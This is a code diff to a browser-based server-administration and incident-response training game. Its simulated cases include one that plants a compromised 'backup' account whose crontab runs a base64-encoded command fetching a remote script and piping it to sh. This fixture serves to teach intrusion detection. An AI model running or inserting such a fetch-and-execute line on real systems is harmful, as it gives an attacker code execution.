@@ -9,7 +9,7 @@ const pick = (r, a) => a[Math.floor(r() * a.length)];
 const two = n => String(n).padStart(2, '0');
 
 // ── nginx config checker, shared by the web cases ───────────────────────────
-const NGX_ARGS = { listen: [1, 9], server_name: [1, 99], root: [1, 1], index: [1, 99], try_files: [2, 99], proxy_pass: [1, 1], proxy_set_header: [2, 2], include: [1, 1], return: [1, 2], deny: [1, 1], allow: [1, 1], location: [1, 2], server: [0, 0], http: [0, 0], events: [0, 0], worker_processes: [1, 1], user: [1, 2], pid: [1, 1], error_log: [1, 2], access_log: [1, 9], sendfile: [1, 1], keepalive_timeout: [1, 2], worker_connections: [1, 1], add_header: [2, 3], client_max_body_size: [1, 1], gzip: [1, 1], autoindex: [1, 1], default_type: [1, 1], expires: [1, 2], log_not_found: [1, 1], internal: [0, 0], alias: [1, 1], proxy_http_version: [1, 1], server_tokens: [1, 1], ssl_certificate: [1, 1], ssl_certificate_key: [1, 1] };
+const NGX_ARGS = { listen: [1, 9], server_name: [1, 99], root: [1, 1], index: [1, 99], try_files: [2, 99], proxy_pass: [1, 1], proxy_set_header: [2, 2], include: [1, 1], return: [1, 2], deny: [1, 1], allow: [1, 1], location: [1, 2], server: [0, 0], http: [0, 0], events: [0, 0], worker_processes: [1, 1], user: [1, 2], pid: [1, 1], error_log: [1, 2], access_log: [1, 9], sendfile: [1, 1], keepalive_timeout: [1, 2], worker_connections: [1, 1], add_header: [2, 3], client_max_body_size: [1, 1], gzip: [1, 1], autoindex: [1, 1], default_type: [1, 1], expires: [1, 2], log_not_found: [1, 1], internal: [0, 0], alias: [1, 1], fastcgi_pass: [1, 1], fastcgi_param: [2, 2], fastcgi_index: [1, 1], proxy_http_version: [1, 1], server_tokens: [1, 1], ssl_certificate: [1, 1], ssl_certificate_key: [1, 1] };
 function nginxErrors(m) {
   const files = ['/etc/nginx/nginx.conf', ...m.children('/etc/nginx/sites-enabled')];
   for (const f of files) {
@@ -202,7 +202,7 @@ const CASES = [
     m.mkdir('/var/www/shop'); m.write('/var/www/shop/robots.txt', 'User-agent: *\n');
     m.service('shop', { desc: 'Shop API', user: 'www-data', cmd: 'node /srv/shop/server.js', procName: 'node', cpu: 3.1, mem: 4.4, listen: [{ proto: 'tcp', addr: '127.0.0.1', port: 3000 }] });
     m.write('/home/admin/.bash_history', 'sudo systemctl restart nginx\nsudo apt install apache2\nsudo systemctl start apache2\n', { owner: 'admin', group: 'admin' });
-    m.lastLog.unshift('jamie    pts/1        10.0.5.77        Sat Nov 30 02:51 - 03:05  (00:14)');
+    m.lastLog.unshift('jamie    pts/1        10.0.5.77        Mon Nov 30 02:51 - 03:05  (00:14)');
     m.users.jamie = { uid: 1003, groups: ['jamie', 'sudo'], home: '/home/jamie', shell: '/bin/bash' };
     m.write('/home/jamie/.bash_history', 'sudo nano /etc/nginx/sites-enabled/shop.conf\nsudo systemctl restart nginx\nsudo systemctl status nginx\nsudo apt install -y apache2\nsudo systemctl start apache2\ncurl localhost\n', { owner: 'jamie', group: 'jamie', mode: 0o600 });
     m.http = req => req.svc === 'apache2' ? { status: 200, body: '<!doctype html><title>Apache2 Debian Default Page: It works</title>\n<h1>Apache2 Debian Default Page</h1>\n' } : (m.services.shop.active === 'active' ? { status: 200, body: '<!doctype html><title>Shop</title><h1>Shop is open</h1>\n' } : { status: 502, body: '<h1>502 Bad Gateway</h1>\n' });
@@ -377,7 +377,7 @@ const CASES = [
     rows.push({ t: 3540, line: () => 'Nov 29 22:59:00 web-03 sshd[22107]: pam_unix(sshd:session): session closed for user backup' });
     rows.push({ t: 3590, line: () => 'Nov 30 02:58:40 web-03 sshd[9921]: Accepted publickey for admin from 10.0.5.99 port 51022 ssh2' });
     m.write('/var/log/auth.log', render(rows), { group: 'adm', mode: 0o640 });
-    m.lastLog = ['admin    pts/0        10.0.5.99        Sat Nov 30 02:58   still logged in', 'backup   pts/1        198.51.100.23    Fri Nov 29 22:51 - 22:59  (00:08)', 'admin    pts/0        10.0.5.99        Fri Nov 29 17:02 - 18:40  (01:38)'];
+    m.lastLog = ['admin    pts/0        10.0.5.99        Mon Nov 30 02:58   still logged in', 'backup   pts/1        198.51.100.23    Fri Nov 29 22:51 - 22:59  (00:08)', 'admin    pts/0        10.0.5.99        Fri Nov 29 17:02 - 18:40  (01:38)'];
     const payload = 'curl -fsSL http://198.51.100.23/k.sh | sh';
     m.crontabs.backup = `# m h  dom mon dow   command\n0 3 * * * /usr/local/bin/backup.sh\n*/10 * * * * echo ${b64e(payload)} | base64 -d | sh\n`;
     const drop = mm => {
@@ -751,7 +751,7 @@ function openCase(id, root, opts = {}) {
         <div class="tk-actions"><button type="button" class="btn ghost sm" id="tk-reset">Reset the machine</button></div>
       </aside>
       <section class="console" aria-label="Terminal">
-        <div class="con-bar"><span class="dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="con-title">${cs.track === 'it' ? 'helpdesk console · ' + cs.host : 'ssh admin@' + cs.host}</span><span class="con-state" id="con-state"></span></div>
+        <div class="con-bar"><span class="dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="con-title">${cs.console || (cs.track === 'it' ? 'helpdesk console · ' + cs.host : 'ssh admin@' + cs.host)}</span><span class="con-state" id="con-state"></span></div>
         <div class="con-body" id="con-body"></div>
         <div class="con-lost" id="con-lost" hidden><p><b>Connection to ${cs.host} closed by remote host.</b></p><p>You enabled the firewall without allowing SSH from your own address, so it dropped your session. On a real server, this is where you call the data centre. Here, you can try again.</p><button type="button" class="btn" id="tk-retry">Reconnect with a fresh machine</button></div>
       </section>
@@ -798,6 +798,7 @@ function openCase(id, root, opts = {}) {
   const boot = () => {
     m = new Machine({ hostname: cs.host });
     cs.setup(m);
+    if (!m.node('/etc/passwd')) m.write('/etc/passwd', m.passwd());
     st.answered = new Set(); st.justSolved = false; st.lost = false;
     root.querySelector('#con-lost').hidden = true;
     root.querySelector('#tk-learned').hidden = !st.solved;
@@ -810,7 +811,7 @@ function openCase(id, root, opts = {}) {
         if (m.flags.lockedOut && !st.lost) { st.lost = true; root.querySelector('#con-lost').hidden = false; body.querySelector('.t-in').disabled = true; }
       },
     });
-    term.print(m.ps ? `PowerShell 7.4 · helpdesk console on ${m.hostname} · domain corp.example\nSigned in as corp\\it.admin (Helpdesk tier 1)` : `Linux ${cs.host} 6.1.0-27-amd64 #1 SMP PREEMPT_DYNAMIC Debian 6.1.115-1 x86_64\nLast login: Sat Nov 30 03:02:11 2026 from 10.0.5.99`, 't-dim');
+    term.print(m.banner ? m.banner : m.ps ? `PowerShell 7.4 · helpdesk console on ${m.hostname} · domain corp.example\nSigned in as corp\\it.admin (Helpdesk tier 1)` : `Linux ${cs.host} 6.1.0-27-amd64 #1 SMP PREEMPT_DYNAMIC Debian 6.1.115-1 x86_64\nLast login: Mon Nov 30 03:02:11 2026 from 10.0.5.99`, 't-dim');
     term.printHTML(`Ticket <b>${cs.no}</b> is assigned to you. Type <code>objectives</code> for the checklist, <code>help</code> for commands, <code>hint</code> if you are stuck.`, 't-note');
     st.justSolved = allObj().every(o => o.done);
     renderObj();
